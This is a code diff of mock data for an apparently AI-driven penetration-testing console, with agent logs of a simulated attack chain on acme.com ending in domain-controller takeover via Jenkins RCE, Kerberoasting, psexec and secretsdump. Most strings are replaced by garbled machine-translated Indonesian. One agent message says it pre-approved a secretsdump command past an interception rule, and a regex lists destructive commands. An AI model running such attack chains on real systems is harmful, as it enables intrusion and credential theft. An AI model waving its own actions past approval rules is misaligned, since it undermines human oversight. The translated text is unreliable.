+      "F-09“ kendalikan bidang DC01 kendali kendalikan semua selesai / secretsdump Ekspor hash bidang semua ”critical(Bukti: psexec svc_deploy@10.10.10.10 + NTDS.dit dump); rantai Upstream fa9→fa10→i13 Lengkap",
   },
   {
     seq: 1304,
@@ -1539,7 +1539,7 @@ export const activity: Activity[] = [
     tool_use_id: "p3-pg",
     summary: "prove_goal(g4, evidence=F-09)",
     detail:
-      "reason：Jenkins 泄露 svc_deploy(Domain Admin) → psexec 控制 DC01 → secretsdump 全域哈希，F-09 已确认，『拿下内部靶标域控 DC01』达成。",
+      "reason: Jenkins bocor svc_deploy(Domain Admin) → psexec kendali kendalikan DC01 → secretsdump hash bidang semua, F-09 Terkonfirmasi, ' kendalikan bidang target Internal Dapatkan DC01' jadi capai.",
   },
   {
     seq: 1305,
@@ -1548,7 +1548,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "prove_goal",
     tool_use_id: "p3-pg",
-    summary: "goal g4 → met；系统提示：g2 仍 open，非最后一个目标，任务未整体收官",
+    summary: "goal g4 → met; Info Sistem: g2 masih open, Target satu setelah paling bukan, Tugas belum keseluruhan resmi terima",
   },
   {
     seq: 1306,
@@ -1565,7 +1565,7 @@ export const activity: Activity[] = [
     worker: "planner",
     ts: T("2026-07-26T03:55:00Z"),
     kind: "round",
-    summary: "第 4 轮 · 后台达成，收敛 g2",
+    summary: "Ke-4 putaran · jadi capai platform setelah, konvergen g2",
   },
   {
     seq: 1401,
@@ -1610,7 +1610,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "add_intent",
     tool_use_id: "p4-ai",
-    summary: "add_intent × 2（收敛 g2 取数，提高优先级）",
+    summary: "add_intent × 2(konvergen g2 jumlah ambil, tingkat dulu prioritas tinggi sebutkan)",
     detail:
       "intents=[\n  { summary: '已登入 admin 后台，枚举用户管理/导出接口并批量拉取用户敏感字段', asset_ids: [admin], parent_ids: [fa1], priority: 9 },\n  { summary: 'api.acme.com 订单 IDOR 遍历 order_id 批量拉取用户订单/PII', asset_ids: [api], parent_ids: [fa2], priority: 9 },\n]\n注：i3/i5 已在 running，本轮以更精准的取数描述 + 提优先级(→9)加码，不重复派同义意图。",
   },
@@ -1639,7 +1639,7 @@ export const activity: Activity[] = [
     intent_id: "i1",
     ts: T("2026-07-24T09:20:00Z"),
     kind: "thinking",
-    summary: "先被动侦察子域，再对存活主机做端口/服务识别。",
+    summary: "Dulu digerak bidang sub pengintaian, Port lakukan Host aktif simpan terhadap lagi / identifikasi Layanan.",
   },
   {
     seq: 11,
@@ -1660,8 +1660,8 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t11",
     summary:
-      "www.acme.com [200] Acme Corp\nadmin.acme.com [200] Acme Admin 登录\napi.acme.com [401]\nshop.acme.com [200]\nvpn.acme.com [200]",
-    detail: "5 个存活子域，其中 admin 是后台登录页。",
+      "www.acme.com [200] Acme Corp \\n admin.acme.com [200] Acme Admin Masuk \\n api.acme.com [401] \\n shop.acme.com [200] \\n vpn.acme.com [200]",
+    detail: "5 bidang sub aktif simpan, di -nya admin halaman Masuk platform setelah adalah.",
   },
   {
     seq: 13,
@@ -1682,7 +1682,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t12",
     summary: "22/tcp ssh OpenSSH 8.9p1\n80/tcp http nginx 1.24.0\n443/tcp https nginx 1.24.0",
-    detail: "开放 22/80/443。",
+    detail: "Letakkan buka 22/80/443.",
   },
   {
     seq: 15,
@@ -1692,7 +1692,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "upsert_asset",
     tool_use_id: "t13",
-    summary: "upsert_asset × 6（子域+服务）",
+    summary: "upsert_asset × 6(bidang sub + Layanan)",
   },
   {
     seq: 16,
@@ -1710,7 +1710,7 @@ export const activity: Activity[] = [
     intent_id: "i1",
     ts: T("2026-07-24T09:40:00Z"),
     kind: "result",
-    summary: "资产侦察完成，发现后台 admin.acme.com，交回图。",
+    summary: "Pengintaian Aset Selesaikan, platform setelah Temuan admin.acme.com, gambar kembali serahkan.",
     input_tokens: 96000,
     output_tokens: 6100,
     cache_read_tokens: 61000,
@@ -1745,7 +1745,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t21",
     summary: "401",
-    detail: "admin/admin 失败。",
+    detail: "admin/admin Gagal.",
   },
   {
     seq: 23,
@@ -1766,7 +1766,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t22",
     summary: "HTTP/1.1 302 Found\nSet-Cookie: session=eyJ…; HttpOnly\nLocation: /dashboard",
-    detail: "admin/admin123 登录成功，拿到会话 cookie。",
+    detail: "admin/admin123 Berhasil masuk, Sesi Mendapatkan cookie.",
   },
   {
     seq: 25,
@@ -1786,8 +1786,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t23",
-    summary: "<title>Acme Admin · 控制台",
-    detail: "确认已进入后台控制台。",
+    summary: "<title>Acme Admin · platform kendali kendalikan",
+    detail: "Konfirmasi sudah masuk platform kendali kendalikan platform setelah.",
   },
   {
     seq: 27,
@@ -1807,7 +1807,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "report_finding",
     tool_use_id: "t24",
-    summary: "finding f-6 已记录，并连到目标 g1（proves）",
+    summary: "finding f-6 sudah rekaman, Target sampai hubung dan g1(proves)",
   },
   {
     seq: 29,
@@ -1815,7 +1815,7 @@ export const activity: Activity[] = [
     intent_id: "i2",
     ts: T("2026-07-26T03:50:00Z"),
     kind: "result",
-    summary: "后台默认口令确认，目标①达成。",
+    summary: "Konfirmasi Kata sandi default backend, Target ① jadi capai.",
     input_tokens: 72000,
     output_tokens: 4800,
     cache_read_tokens: 48000,
@@ -1872,7 +1872,7 @@ export const activity: Activity[] = [
     tool_use_id: "t42",
     summary:
       "Parameter: q (GET) — error-based, MSSQL\navailable databases [4]: acme_prod, information_schema, master, tempdb",
-    detail: "确认可注入，枚举出 4 个库。",
+    detail: "Konfirmasi dapat diinjeksi, keluar enum 4 pustaka.",
   },
   {
     seq: 45,
@@ -1892,7 +1892,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "report_finding",
     tool_use_id: "t43",
-    summary: "finding f-1 已记录",
+    summary: "finding f-1 sudah rekaman",
   },
   {
     seq: 47,
@@ -1900,7 +1900,7 @@ export const activity: Activity[] = [
     intent_id: "i4",
     ts: T("2026-07-26T01:20:00Z"),
     kind: "result",
-    summary: "SQL 注入确认。",
+    summary: "SQL Konfirmasi Injeksi.",
     input_tokens: 118000,
     output_tokens: 7400,
     cache_read_tokens: 82000,
@@ -1976,7 +1976,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "report_finding",
     tool_use_id: "t53",
-    summary: "finding f-2 已记录",
+    summary: "finding f-2 sudah rekaman",
   },
   {
     seq: 57,
@@ -1994,7 +1994,7 @@ export const activity: Activity[] = [
     intent_id: "i3",
     ts: T("2026-07-26T03:56:00Z"),
     kind: "thinking",
-    summary: "已有后台会话，枚举管理接口，找能批量导出用户敏感数据的入口（目标②）。",
+    summary: "Sudah ada Sesi platform setelah, Kelola enum Antarmuka, pintu masuk data sensitif Pengguna Ekspor Massal dapat cari (Target ②).",
   },
   {
     seq: 61,
@@ -2015,7 +2015,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t61",
     summary: '{ "total": 12840, "items": [ { "id":1, "email":"a***@acme.com", "phone":"139****" } ] }',
-    detail: "管理接口可分页返回全部用户（含邮箱/手机号），约 1.28 万条。",
+    detail: "Kelola Antarmuka dapat dibagi Pengguna Semua Mengembalikan halaman (Email mengandung / Nomor ponsel), sekitar 1.28 sepuluh ribu.",
   },
   {
     seq: 63,
@@ -2054,7 +2054,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "tg1",
     summary: "200",
-    detail: ".git 目录对外可访问。",
+    detail: ".git luar terhadap catat item dapat diakses.",
   },
   {
     seq: 313,
@@ -2074,8 +2074,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "tg2",
-    summary: "还原 214 个文件；HEAD=main。config.php / db.php 在列。",
-    detail: "完整后端源码已还原到 /tmp/acme。",
+    summary: "Asli masih 214 Berkas; HEAD=main.config.php / db.php kolom Di.",
+    detail: "Kode sumber Backend Lengkap sudah masih sampai asli /tmp/acme.",
   },
   {
     seq: 315,
@@ -2161,7 +2161,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t6b",
     summary: "报错栈含 com.alibaba.fastjson.JSONException（1.2.24）",
-    detail: "确认 Fastjson 1.2.24 —— 对应 JdbcRowSetImpl JNDI 注入 RCE。",
+    detail: "Konfirmasi Fastjson 1.2.24 —— terhadap harus JdbcRowSetImpl JNDI Injeksi RCE.",
   },
   {
     seq: 325,
@@ -2169,7 +2169,7 @@ export const activity: Activity[] = [
     intent_id: "i6",
     ts: T("2026-07-25T14:40:00Z"),
     kind: "result",
-    summary: "指纹命中 Fastjson 1.2.24，反序列化 RCE 面成立，交给利用意图。",
+    summary: "Cocok Fingerprint Fastjson 1.2.24, Deserialisasi RCE dirikan jadi permukaan, Intent gunakan keuntungan beri serahkan.",
     input_tokens: 64000,
     output_tokens: 4100,
     cache_read_tokens: 42000,
@@ -2225,8 +2225,8 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t7b",
-    summary: "LDAP 收到请求 → 加载 ReverseShell → nc 监听收到连接",
-    detail: "payload 成功触发。",
+    summary: "LDAP Permintaan sampai terima → Memuat ReverseShell → nc Hubungkan sampai terima dengar pantau",
+    detail: "payload Berhasil Pemicu.",
   },
   {
     seq: 335,
@@ -2321,7 +2321,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t8b",
     summary: "uid=0(root) gid=0(root) groups=0(root)",
-    detail: "已提权 root。",
+    detail: "Sudah sebutkan hak root.",
   },
   {
     seq: 345,
@@ -2416,7 +2416,7 @@ export const activity: Activity[] = [
     kind: "tool_result",
     tool: "bash",
     tool_use_id: "t10a",
-    summary: "FS01 [+] acme.local\\sa:Acme@2021 (Pwn3d!)\nDC01 [-] 认证失败",
+    summary: "FS01 [+] acme.local \\\\ sa:Acme@2021 (Pwn3d!) \\n DC01 [-] Autentikasi Gagal",
     detail: "FS01 上 sa 口令复用成功且有管理员权限；DC01 不通。",
   },
   {
@@ -2435,7 +2435,7 @@ export const activity: Activity[] = [
     intent_id: "i11",
     ts: T("2026-07-25T21:32:00Z"),
     kind: "thinking",
-    summary: "JENKINS 8080 直接可访问，先看 /script 控制台是否需要认证。",
+    summary: "JENKINS 8080 hubungkan langsung dapat diakses, lihat dulu /script platform kendali kendalikan Apakah Autentikasi perlu.",
   },
   {
     seq: 371,
@@ -2456,7 +2456,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t11a",
     summary: "200",
-    detail: "Script Console 无需登录即可访问。",
+    detail: "Script Console yaitu Masuk perlu tanpa dapat diakses.",
   },
   {
     seq: 373,
@@ -2477,7 +2477,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t11b",
     summary: "nt authority\\system",
-    detail: "Groovy 以 SYSTEM 权限执行。",
+    detail: "Groovy dengan SYSTEM Eksekusi Izin.",
   },
   {
     seq: 375,
@@ -2487,7 +2487,7 @@ export const activity: Activity[] = [
     kind: "tool_use",
     tool: "bash",
     tool_use_id: "t11c",
-    summary: "curl -s -d 'script=...' http://10.10.10.20:8080/scriptText  # 导出 Jenkins 凭据库",
+    summary: "curl -s -d 'script=...' http://10.10.10.20:8080/scriptText # Ekspor Jenkins pustaka berdasarkan kredensial",
   },
   {
     seq: 376,
@@ -2498,7 +2498,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t11c",
     summary: "acme\\svc_deploy : Deploy@Acme2024\nacme\\svc_build : Build#2023!",
-    detail: "两个域服务账号明文口令导出。",
+    detail: "Ekspor Kata sandi teks jelas Akun Layanan bidang dua.",
   },
   {
     seq: 377,
@@ -2516,7 +2516,7 @@ export const activity: Activity[] = [
     intent_id: "i11",
     ts: T("2026-07-25T21:50:00Z"),
     kind: "result",
-    summary: "Jenkins 未授权 RCE 确认，并导出两个域服务账号凭据。",
+    summary: "Jenkins belum otorisasi RCE Konfirmasi, berdasarkan kredensial Akun Layanan bidang dua Ekspor dan.",
     input_tokens: 96000,
     output_tokens: 6200,
     cache_read_tokens: 64000,
@@ -2530,7 +2530,7 @@ export const activity: Activity[] = [
     intent_id: "i12",
     ts: T("2026-07-25T22:42:00Z"),
     kind: "thinking",
-    summary: "用 svc_deploy 凭据做域认证，然后 GetUserSPNs 请求可 Kerberoast 的服务账号 TGS。",
+    summary: "Gunakan svc_deploy Autentikasi bidang lakukan berdasarkan kredensial, kemudian GetUserSPNs Permintaan dapat Kerberoast Akun Layanan TGS.",
   },
   {
     seq: 381,
@@ -2572,7 +2572,7 @@ export const activity: Activity[] = [
     tool: "bash",
     tool_use_id: "t12b",
     summary: "$krb5tgs$23$*svc_sql$...:Sql@2020",
-    detail: "8 分钟破出口令 Sql@2020。",
+    detail: "8 Kata sandi keluar rusak menit Sql@2020.",
   },
   {
     seq: 385,
@@ -2685,7 +2685,7 @@ export const activity: Activity[] = [
     intent_id: "i13",
     ts: T("2026-07-26T00:20:00Z"),
     kind: "result",
-    summary: "域控 DC01 拿下，secretsdump 导出全域哈希，靶标达成。",
+    summary: "Kendalikan bidang DC01 Dapatkan, secretsdump Ekspor hash bidang semua, jadi capai target.",
     input_tokens: 144000,
     output_tokens: 9200,
     cache_read_tokens: 96000,
@@ -2702,14 +2702,14 @@ export const activity: Activity[] = [
     summary:
       "admin.acme.com 是 Element-UI 后台，无验证码、无速率限制。建议先默认口令表(admin/admin123)再上字典。我已注入一条高优意图给 work agent。",
   },
-  { seq: 72, worker: "mainagent", ts: T("2026-07-26T03:52:00Z"), kind: "user", summary: "拿到后台了，接下来重点？" },
+  { seq: 72, worker: "mainagent", ts: T("2026-07-26T03:52:00Z"), kind: "user", summary: "Platform setelah Mendapatkan, titik ulang turun hubungkan?" },
   {
     seq: 73,
     worker: "mainagent",
     ts: T("2026-07-26T03:52:08Z"),
     kind: "text",
     summary:
-      "目标②是读用户敏感数据：并行推进「后台用户接口枚举」与「API IDOR」。注意批量导出会触发拦截规则，需要你审批放行。",
+      "Target ② data sensitif Pengguna baca adalah: masuk dorong baris dan “ enum Antarmuka Pengguna platform setelah ” dan “API IDOR”. Aturan intersepsi Pemicu akan Ekspor Massal perhatian, baris letakkan Persetujuan kamu perlu.",
   },
   {
     seq: 400,
@@ -2741,7 +2741,7 @@ export const activity: Activity[] = [
     summary:
       "对，/script 无鉴权直接 Groovy RCE。我已注入一条提示让 worker 优先打 Jenkins —— 拿下后可以导出域凭据，再配合 Kerberoasting 打域控。",
   },
-  { seq: 404, worker: "mainagent", ts: T("2026-07-26T00:22:00Z"), kind: "user", summary: "DC01 拿下了？给个总结。" },
+  { seq: 404, worker: "mainagent", ts: T("2026-07-26T00:22:00Z"), kind: "user", summary: "DC01 Dapatkan? akhir total beri." },
   {
     seq: 405,
     worker: "mainagent",
@@ -2999,7 +2999,7 @@ export const audit: Audit = {
       ts: T("2026-07-26T00:06:00Z"),
       tool: "bash",
       action: "allow",
-      command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc  # 已审批放行",
+      command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc # sudah persetujuan baris letakkan",
     },
   ],
 };
@@ -3064,11 +3064,11 @@ export const agents: Agent[] = [
   {
     id: "1001",
     key: "retester",
-    name: "漏洞复测",
+    name: "Uji ulang Kerentanan",
     role: "assistant",
     builtin: false,
     enabled: true,
-    description: "从漏洞详情手动启动，保存独立复测结论",
+    description: "Detail Kerentanan dari gerak mulai Manual, Simpan teori akhir uji ulang mandiri",
     max_turns: 0,
     mcp_count: 0,
     skill_count: 0,
@@ -3094,7 +3094,7 @@ export const agents: Agent[] = [
     role: "planner",
     builtin: true,
     enabled: true,
-    description: "读探索路线、判断目标达成、生成意图",
+    description: "Garis rute indeks jelajahi baca, jadi capai Target putus nilai, Buat Intent",
     max_turns: 0,
     mcp_count: 1,
     skill_count: 2,
@@ -3103,7 +3103,7 @@ export const agents: Agent[] = [
   {
     id: "3",
     key: "mainagent",
-    name: "主 Agent",
+    name: "Utama Agent",
     role: "mainagent",
     builtin: true,
     enabled: true,
@@ -3121,7 +3121,7 @@ export const agents: Agent[] = [
     role: "worker",
     builtin: true,
     enabled: true,
-    description: "claim 意图 → 跑 Kali 工具 → 图写回",
+    description: "claim Intent → berjalan Kali Perkakas → kembali tulis gambar",
     max_turns: 40,
     run_seconds: 1800,
     web_search: false,
@@ -3133,11 +3133,11 @@ export const agents: Agent[] = [
   {
     id: "5",
     key: "recon-bot",
-    name: "侦察机器人（自定义）",
+    name: "Orang mesin pengintaian (Kustom)",
     role: "custom",
     builtin: false,
     enabled: true,
-    description: "定时对新资产做被动侦察",
+    description: "Lakukan Aset Baru terhadap waktu tetap digerak pengintaian",
     max_turns: 12,
     mcp_count: 1,
     skill_count: 1,
@@ -3146,9 +3146,9 @@ export const agents: Agent[] = [
 ];
 
 const promptVars: PromptVar[] = [
-  { name: "Goal", description: "当前任务目标", example: "拿到 acme.com 后台管理权限", source: "runtime" },
-  { name: "AssetSummary", description: "资产图概览", example: "6 子域 / 3 IP / 4 应用 / 4 端点", source: "distilled" },
-  { name: "RouteHint", description: "探索路线提示", example: "优先后台与 API 越权面", source: "exploration" },
+  { name: "Goal", description: "当前任务目标", example: "Mendapatkan acme.com Kelola platform setelah Izin", source: "runtime" },
+  { name: "AssetSummary", description: "Ringkasan gambar Aset", example: "6 bidang sub / 3 IP / 4 Aplikasi / 4 titik ujung", source: "distilled" },
+  { name: "RouteHint", description: "Info garis rute indeks jelajahi", example: "Platform setelah prioritas dan API permukaan Akses berlebih", source: "exploration" },
 ];
 
 const promptVersions: PromptVersion[] = [
@@ -3201,13 +3201,13 @@ export const mcpServers: MCPServer[] = [
 export const mcpToolsById: Record<number, MCPTool[]> = {
   1: [
     { name: "host_info", description: "查询某 IP 的 Shodan 主机信息" },
-    { name: "search", description: "Shodan 搜索" },
-    { name: "dns_resolve", description: "DNS 解析" },
+    { name: "search", description: "Shodan Cari" },
+    { name: "dns_resolve", description: "DNS Urai" },
   ],
   2: [
     { name: "browser_navigate", description: "浏览器打开 URL" },
     { name: "browser_click", description: "点击元素" },
-    { name: "browser_snapshot", description: "抓取可访问性快照" },
+    { name: "browser_snapshot", description: "Ambil dapat diakses snapshot sifat" },
   ],
 };
 
@@ -3215,7 +3215,7 @@ export const mcpToolsById: Record<number, MCPTool[]> = {
 export const skills: SkillItem[] = [
   {
     name: "api-recon",
-    description: "对 REST/GraphQL API 做侦察与越权面枚举；发现新 API 端点时使用。",
+    description: "Terhadap REST/GraphQL API pengintaian lakukan dan enum permukaan Akses berlebih; Temuan Baru API gunakan membuat waktu titik ujung.",
     license: "MIT",
     mcps: [],
     files: ["SKILL.md", "scripts/enum.py"],
@@ -3269,7 +3269,7 @@ export const tools: Tool[] = [
   {
     key: "report_finding",
     system: true,
-    description: "上报一个安全发现并连到相关节点",
+    description: "Node Terkait sampai hubung dan Temuan Aman satu laporan atas",
     schema: {
       type: "object",
       properties: {
@@ -3288,7 +3288,7 @@ export const tools: Tool[] = [
   {
     key: "upsert_asset",
     system: true,
-    description: "写入/更新资产节点",
+    description: "Tulis / Perbarui Node Aset",
     schema: { type: "object", properties: { type: { type: "string" }, value: { type: "string" } } },
     agents: ["worker"],
     enabled: true,
@@ -3298,7 +3298,7 @@ export const tools: Tool[] = [
   {
     key: "list_goals",
     system: true,
-    description: "列出当前任务的目标与达成状态",
+    description: "Keluar kolom Tugas saat ini Target dan Status jadi capai",
     schema: { type: "object", properties: {} },
     agents: ["planner"],
     enabled: true,
@@ -3308,7 +3308,7 @@ export const tools: Tool[] = [
   {
     key: "nuclei_scan",
     system: false,
-    description: "自定义：用 nuclei 跑指定模板",
+    description: "Kustom: gunakan nuclei Templat tetap tunjuk berjalan",
     schema: {
       type: "object",
       properties: { target: { type: "string" }, template: { type: "string" } },
@@ -3381,14 +3381,14 @@ export const llmPool: LLMPoolStatus = {
 export const interceptRules: InterceptRule[] = [
   {
     id: 1,
-    name: "破坏性命令需审批",
+    name: "Persetujuan perlu Perintah sifat rusak",
     enabled: true,
     priority: 10,
     match_target: "tool_input",
     match_type: "regex",
     pattern: "rm\\s+-rf|mkfs|dd\\s+if=",
     action: "ask",
-    message: "检测到破坏性命令，需人工审批",
+    message: "Deteksi Perintah sifat rusak sampai, Persetujuan kerja orang perlu",
     timeout_enabled: true,
     timeout_seconds: 120,
     timeout_action: "deny",
@@ -3397,7 +3397,7 @@ export const interceptRules: InterceptRule[] = [
   },
   {
     id: 2,
-    name: "外发流量直接拒绝",
+    name: "Tolak hubungkan langsung Lalu lintas kirim luar",
     enabled: true,
     priority: 20,
     match_target: "tool_input",
@@ -3436,12 +3436,12 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: "dd if=/dev/zero of=/tmp/x" },
     status: "denied",
-    reason: "破坏性命令需审批",
+    reason: "Persetujuan perlu Perintah sifat rusak",
     created_at: T("2026-07-25T20:00:00Z"),
     decided_at: T("2026-07-25T20:01:00Z"),
     conv_title: "",
     conv_agent_key: "",
-    rule_name: "破坏性命令需审批",
+    rule_name: "Persetujuan perlu Perintah sifat rusak",
   },
   {
     id: 91,
@@ -3465,12 +3465,12 @@ export const interceptHistory: InterceptApprovalRow[] = [
     tool_name: "bash",
     tool_input: { command: "impacket-secretsdump acme.local/svc_deploy@10.10.10.10 -just-dc" },
     status: "allowed",
-    reason: "外发流量直接拒绝",
+    reason: "Tolak hubungkan langsung Lalu lintas kirim luar",
     created_at: T("2026-07-26T00:05:00Z"),
     decided_at: T("2026-07-26T00:06:00Z"),
     conv_title: "",
     conv_agent_key: "",
-    rule_name: "外发流量直接拒绝",
+    rule_name: "Tolak hubungkan langsung Lalu lintas kirim luar",
   },
   {
     id: 93,
@@ -3493,7 +3493,7 @@ interceptHistory.unshift({
   task_id: "t-acme-web",
   agent_name: "work#1",
   tool_name: "Write",
-  tool_input: { path: "reports/summary.md", content: "# 检查摘要\n\n本轮验证已完成，整理已有证据与后续建议。" },
+  tool_input: { path: "reports/summary.md", content: "# Periksa Ringkasan \\n \\n Verifikasi putaran ini Selesai, kelola utuh sudah ada Bukti dan disarankan lanjut setelah." },
   status: "allowed",
   decision_source: "model",
   reason: "[模型] 将已有检查结论写入本地报告，不修改业务数据。",
@@ -3512,7 +3512,7 @@ export const interceptDetails: Record<number, InterceptAudit> = {
     input_digest: "a3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458eca3b458ec1234",
     user_message: "请整理已经完成的检查，将结论和证据索引写入 reports/summary.md。\n保留待验证项，不修改业务数据。",
     context: [
-      { kind: "user", text: "汇总本轮已有证据，生成检查摘要。" },
+      { kind: "user", text: "Putaran ini ringkasan sudah ada Bukti, Buat Periksa Ringkasan." },
       {
         kind: "tool_use",
         tool: "Read",
@@ -3523,7 +3523,7 @@ export const interceptDetails: Record<number, InterceptAudit> = {
         kind: "tool_result",
         tool: "Read",
         tool_use_id: "call-read-evidence",
-        text: "已读取 3 条证据索引。\n记录包含请求时间、结果摘要和本地文件位置。",
+        text: "Ambil Sudah dibaca 3 kutip indeks Bukti. \\n waktu Permintaan berisi Rekaman, Ringkasan hasil akhir dan posisi Berkas Lokal.",
       },
     ],
     captured_at: T("2026-07-26T08:00:00Z"),
@@ -3533,7 +3533,7 @@ export const interceptDetails: Record<number, InterceptAudit> = {
     config_digest: "b4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fdb4c569fd1234",
     profile_id: 1,
     execution_status: "succeeded",
-    output: "Successfully wrote reports/summary.md\n共写入 68 个字符。",
+    output: "Successfully wrote reports/summary.md \\n Tulis total 68 karakter.",
     execution_ended_at: T("2026-07-26T08:00:03Z"),
   },
   93: {
@@ -3556,7 +3556,7 @@ export const conversations: Conversation[] = [
   {
     id: 1,
     agent_key: "mainagent",
-    title: "acme 后台切入点讨论",
+    title: "acme diskusi titik masuk potong platform setelah",
     llm_profile_id: 1,
     pinned: true,
     pinned_at: T("2026-07-26T04:00:00Z"),
@@ -3574,7 +3574,7 @@ export const conversations: Conversation[] = [
   {
     id: 3,
     agent_key: "mainagent",
-    title: "内网横向 · DMZ→域控攻击路径规划",
+    title: "Ke horizontal jaringan dalam · DMZ→ rencana jalur Serangan kendalikan bidang",
     llm_profile_id: 1,
     created_at: T("2026-07-25T15:45:00Z"),
     updated_at: T("2026-07-26T00:25:00Z"),
@@ -3608,7 +3608,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c11",
       summary: "element-ui\ncsrf",
-      detail: "Element-UI 后台，有 CSRF token 但无验证码。",
+      detail: "Element-UI platform setelah, ada CSRF token kode Verifikasi tanpa tetapi.",
     },
     {
       seq: 5,
@@ -3757,7 +3757,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       tool: "bash",
       tool_use_id: "c31",
       summary: "200",
-      detail: "/script 可直接访问，无需认证。",
+      detail: "/script dapat dilangsung akses hubungkan, Autentikasi perlu tanpa.",
     },
     {
       seq: 7,
@@ -3772,7 +3772,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       worker: "user",
       ts: T("2026-07-25T23:25:00Z"),
       kind: "user",
-      summary: "域账号拿到了，svc_deploy 是 Domain Admins，直接上域控？",
+      summary: "Mendapatkan Akun bidang, svc_deploy adalah Domain Admins, kendalikan bidang atas hubungkan langsung?",
     },
     {
       seq: 9,
@@ -3782,7 +3782,7 @@ export const conversationMessages: Record<number, Activity[]> = {
       summary:
         "是的。svc_deploy + Domain Admins = 可以 psexec 直取 DC01。拿到后做 secretsdump 导全域哈希，收官。注意 secretsdump 会触发拦截规则，我提前帮你放行了。",
     },
-    { seq: 10, worker: "user", ts: T("2026-07-26T00:22:00Z"), kind: "user", summary: "靶标拿下了，攻击链总结一下。" },
+    { seq: 10, worker: "user", ts: T("2026-07-26T00:22:00Z"), kind: "user", summary: "Dapatkan target, bawah satu akhir total rantai Serangan." },
     {
       seq: 11,
       worker: "mainagent",
@@ -3863,7 +3863,7 @@ export const coverageGraph = {
       domain: "www.acme.com",
       url: "https://www.acme.com",
       port: 443,
-      page_title: "Acme 首页",
+      page_title: "Acme Halaman pertama",
       status_code: 200,
     },
     {
@@ -3909,7 +3909,7 @@ export const coverageGraph = {
       domain: "admin.acme.com",
       url: "https://admin.acme.com",
       port: 443,
-      page_title: "后台登录",
+      page_title: "Masuk platform setelah",
       status_code: 200,
     },
     {
@@ -3960,10 +3960,10 @@ export function nodeAssetsFor(nodeId: string): FindingAsset[] {
 export function assetRefsFor(_assetId: number) {
   return {
     intents: [
-      { id: 12, kind: "intent", state: "done", summary: "对 www.acme.com 搜索接口做 SQL 注入探测" },
+      { id: 12, kind: "intent", state: "done", summary: "Terhadap www.acme.com Cari lakukan Antarmuka SQL uji jelajahi Injeksi" },
       { id: 18, kind: "intent", state: "running", summary: "枚举 api.acme.com 的对象越权 (IDOR)" },
     ],
-    facts: [{ id: 34, kind: "fact", state: "confirmed", summary: "search?q= 参数可注入，报错回显 MySQL 语法错误" }],
+    facts: [{ id: 34, kind: "fact", state: "confirmed", summary: "search?q= Parameter dapat diinjeksi, tampilkan kembali salah laporan MySQL sintaks Salah" }],
     findings: [{ id: 41, kind: "finding", state: "confirmed", summary: "[高] SQL 注入 www.acme.com/search?q=" }],
   };
 }
@@ -4039,7 +4039,7 @@ export const commandRecords = [
     worker: "worker-1",
     tool: "bash",
     command: JSON.stringify({ command: "curl -s 'https://www.acme.com/search?q=test'" }),
-    output: "HTTP/1.1 200 OK\nContent-Length: 12034\n<html>… 搜索结果页 …</html>",
+    output: "HTTP/1.1 200 OK \\n Content-Length: 12034 \\n <html>... halaman Hasil pencarian...</html>",
     is_error: false,
     created_at: T("2026-08-09T02:10:00Z"),
   },
@@ -4091,7 +4091,7 @@ export const llmRecords = [
     id: 1,
     ts: T("2026-08-09T02:10:02Z"),
     model: "claude-opus-4-8",
-    profile_name: "默认",
+    profile_name: "Default",
     session_id: "exp1-worker-i12",
     task_id: "t-001",
     worker: "worker-1",
@@ -4106,7 +4106,7 @@ export const llmRecords = [
     id: 2,
     ts: T("2026-08-09T02:11:40Z"),
     model: "claude-opus-4-8",
-    profile_name: "默认",
+    profile_name: "Default",
     session_id: "exp1-planner",
     task_id: "t-001",
     worker: "planner",
@@ -4121,7 +4121,7 @@ export const llmRecords = [
     id: 3,
     ts: T("2026-08-09T02:15:20Z"),
     model: "claude-opus-4-8",
-    profile_name: "默认",
+    profile_name: "Default",
     session_id: "exp1-worker-i18",
     task_id: "t-001",
     worker: "worker-2",
@@ -4136,7 +4136,7 @@ export const llmRecords = [
     id: 4,
     ts: T("2026-08-09T02:16:05Z"),
     model: "claude-opus-4-8",
-    profile_name: "默认",
+    profile_name: "Default",
     session_id: "exp1-worker-i18",
     task_id: "t-001",
     worker: "worker-2",
@@ -4193,7 +4193,7 @@ export function llmRecordDetail(id: number, records = llmRecords) {
       tools: [
         {
           name: "bash",
-          description: "在目标环境中执行一条 shell 命令并返回其输出。",
+          description: "Satu Eksekusi di lingkungan Target Di shell Output -nya Mengembalikan dan Perintah.",
           input_schema: { type: "object", properties: { command: { type: "string" } }, required: ["command"] },
         },
       ],
@@ -4204,7 +4204,7 @@ export function llmRecordDetail(id: number, records = llmRecords) {
